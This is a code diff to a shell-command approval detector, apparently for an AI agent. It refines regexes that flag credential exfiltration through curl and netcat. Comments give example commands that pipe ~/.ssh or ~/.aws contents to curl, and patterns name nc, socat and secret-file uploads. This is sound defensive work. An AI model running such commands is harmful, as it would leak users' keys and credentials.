@@ -21,6 +21,7 @@ from approval.detection.git_options import _GIT, _GIT_PUSH, _GIT_PUSH_ARGS, _joi
 from approval.detection.config_set import _HERMES_CONFIG_SET_APPROVAL_POLICY
 from approval.detection.env_split import _env_split_payload
 from approval.detection.fetch_exec import (
+    _LINE_WRAPPERS_RE,
     _PIPE_PATH_PREFIX_RE,
     _PIPE_WRAPPERS_RE,
     DownloadThenRunMatcher,
@@ -81,9 +82,11 @@ _SECRET_VAR = r'\$\{?\w*(?:key|token|secret|passwd|password|credential)\w*\}?'
 _UPLOAD_FLAG = (r'(?<!\S)(?:(?-i:-[a-zA-Z]*[dFT])|--data(?:-binary|-raw|-urlencode|-ascii)?|--form(?:-string)?'
                 r'|--upload-file|--json|--post-(?:data|file)|--body-(?:data|file))')
 _INVISIBLE_UNICODE_DESCRIPTION = "invisible or bidirectional Unicode control character (possible obfuscation)"
-# What a pipe can carry off: those files, or a whole key folder (`tar cz ~/.ssh | curl -T - URL`), not one that
-# is only mounted (`docker run -v ~/.aws:/root/.aws ... | curl -d @- URL`).
-_SECRET_PIPE_SOURCE = rf'(?:{_SECRET_FILE_ANYWHERE}|{_HOME_PREFIX}\.(?:ssh|aws|gnupg)(?![\w.:-]))'
+# What a pipe can carry off: those files, or a key folder an archiver packs (`tar cz ~/.ssh | curl -T - URL`). A folder
+# any other program names is not sent (`docker run -v ~/.aws:/root/.aws ... | curl -d @- URL`).
+_ARCHIVER_RE = r'\b(?:(?:bsd)?tar|zip|7z)\b'
+_SECRET_PIPE_SOURCE = (rf'(?:{_SECRET_FILE_ANYWHERE}|{_ARCHIVER_RE}(?:(?!{_ARCHIVER_RE})[^|;&\n])*?'
+                       rf'{_HOME_PREFIX}\.(?:ssh|aws|gnupg)(?![\w.-]))')
 _NETCAT_RE = r'(?:nc|ncat|netcat|socat)(?:\.\w+)?(?=[\s<>]|&>)'
 _CREDENTIAL_NETCAT_DESCRIPTION = "send a credential file through nc/socat (possible exfiltration)"
 _CREDENTIAL_UPLOAD_DESCRIPTION = "upload a secret or credential file via curl/wget (possible exfiltration)"
@@ -734,7 +737,7 @@ DANGEROUS_PATTERNS = [
     # A detection variant breaks the line after the `&` of `2>&1`; it is still the same command.
     # The scan for the pipe ends at the next credential, whose own search covers the rest: a long run stays linear.
     (rf'{_SECRET_PIPE_SOURCE}(?:(?!{_SECRET_PIPE_SOURCE}|\|\|)[^;&\n]|(?<=[>|])&)*\|(?!\|)&?\s*{_PIPE_WRAPPERS_RE}{_PIPE_PATH_PREFIX_RE}{_NETCAT_RE}', _CREDENTIAL_NETCAT_DESCRIPTION),
-    (_CMDPOS + rf'{_PIPE_WRAPPERS_RE}{_PIPE_PATH_PREFIX_RE}{_NETCAT_RE}(?:(?!\b(?:file|g?open):)[^\n;&|#<]|(?<!\s)#|(?<=>)&\s*+|(?<![<>])&(?=>))*+(?:<|(?:file|g?open):)(?:[^\n;&|#]|(?<!\s)#)*{_SECRET_FILE_ANYWHERE}',
+    (_CMDPOS + rf'{_LINE_WRAPPERS_RE}{_PIPE_PATH_PREFIX_RE}{_NETCAT_RE}(?:(?!\b(?:file|g?open):)[^\n;&|#<]|(?<!\s)#|(?<=>)&\s*+|(?<![<>])&(?=>))*+(?:<|(?:file|g?open):)(?:[^\n;&|#]|(?<!\s)#)*{_SECRET_FILE_ANYWHERE}',
      _CREDENTIAL_NETCAT_DESCRIPTION),
     # Invisible / bidirectional Unicode controls make the command the user approves differ from what runs.
     # ZWJ between emoji (family/flag sequences) is ordinary text; variation selectors are checked on the
